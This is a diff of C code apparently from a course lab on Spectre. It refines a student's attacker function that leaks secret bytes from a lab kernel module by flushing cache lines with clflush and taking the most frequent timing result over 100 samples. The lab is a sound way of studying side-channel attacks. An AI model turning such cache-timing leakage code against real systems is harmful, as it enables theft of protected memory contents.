@@ -11,12 +11,13 @@
 #include "labspectre.h"
 #include "labspectreipc.h"
 
+#define NUMBER_OF_TRAINING_SAMPLES 100
 #define L2_L3_THRESHOLD 120     // 118 (Threshold from Lab 2: 1.5.txt) + 2
 
 // Iterates through the frequency array to find which value has the highest count
 int mode(int frequency[], int length) {
-    int max_count = 0;
-    int most_occurring_value = 0;
+    int max_count = -1;
+    int most_occurring_value = -1;
 
     for (int i = 0; i < length; i++) {
         if (frequency[i] > max_count) {
@@ -66,14 +67,13 @@ int run_attacker(int kernel_fd, char *shared_memory) {
         // Feel free to create helper methods as necessary.
         // Use "call_kernel_part1" to interact with the kernel module
         // Find the value of leaked_byte for offset "current_offset"
-        // leaked_byte = ??
 
         // Stores the frequency of each inferred value within a 100-sample window to reduce noise
         // by selecting the most frequent value
         int frequency[SHD_SPECTRE_LAB_SHARED_MEMORY_NUM_PAGES];
         memset(frequency, 0, sizeof(frequency));
 
-        for (int i = 0; i < 100; i++) {
+        for (int i = 0; i < NUMBER_OF_TRAINING_SAMPLES; i++) {
             // Evicts the entire 256-page memory region from cache using clflush
             for (int j = 0; j < SHD_SPECTRE_LAB_SHARED_MEMORY_NUM_PAGES; j++) {
                 uintptr_t base_address = (uintptr_t) shared_memory;
